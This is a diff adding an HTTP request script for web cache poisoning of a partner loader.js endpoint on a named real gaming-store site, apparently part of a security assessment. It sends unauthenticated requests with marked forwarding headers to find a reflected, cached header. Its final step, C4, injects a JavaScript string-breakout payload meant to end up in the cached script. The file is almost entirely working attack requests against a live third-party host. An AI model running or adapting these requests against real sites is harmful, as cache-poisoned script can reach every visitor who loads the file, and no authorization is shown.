@@ -1,0 +1,49 @@
+# srv-01 — partner loader cache poisoning. Unauth, no cookies. >=2 s apart. {{N*}} = fresh 10-hex nonce.
+### C0 (baseline, unique key)
+GET /api/banner/partner/loader.js?igqa={{N1}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+
+### C0b (identical repeat -> expect HIT)
+GET /api/banner/partner/loader.js?igqa={{N1}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+
+### C1 (detector — each header carries a unique marker)
+GET /api/banner/partner/loader.js?igqa={{N2}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+X-Forwarded-Host: xfh{{N2}}.igqa.invalid
+X-Host: xh{{N2}}.igqa.invalid
+X-Forwarded-Server: xfs{{N2}}.igqa.invalid
+X-Original-Host: xoh{{N2}}.igqa.invalid
+Forwarded: host=fwd{{N2}}.igqa.invalid
+X-Forwarded-Port: 4433
+X-Forwarded-Proto: http
+Accept-Language: zz-ZZ
+
+### C2 (conditional — ONLY the attributed header, fresh key)
+GET /api/banner/partner/loader.js?igqa={{N3}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+{{ATTRIBUTED_HEADER}}: {{ATTRIBUTED_VALUE_WITH_N3}}
+
+### C3 (conditional — no header, same key as C2 -> HIT + marker = proof)
+GET /api/banner/partner/loader.js?igqa={{N3}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+
+### C4 (operator decision; only if C2 reflection is raw inside a JS string)
+GET /api/banner/partner/loader.js?igqa={{N4}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+Accept: */*
+{{ATTRIBUTED_HEADER}}: x{{N4}}.igqa.invalid'+console.log('igqa{{N4}}')+'
+
+### cleanup
+# Nothing to delete: own-key CF entries (?igqa={{N1..N4}}) expire <=30 d; record them in evidence/server-layer-2026-12-15/srv-01-keys.txt
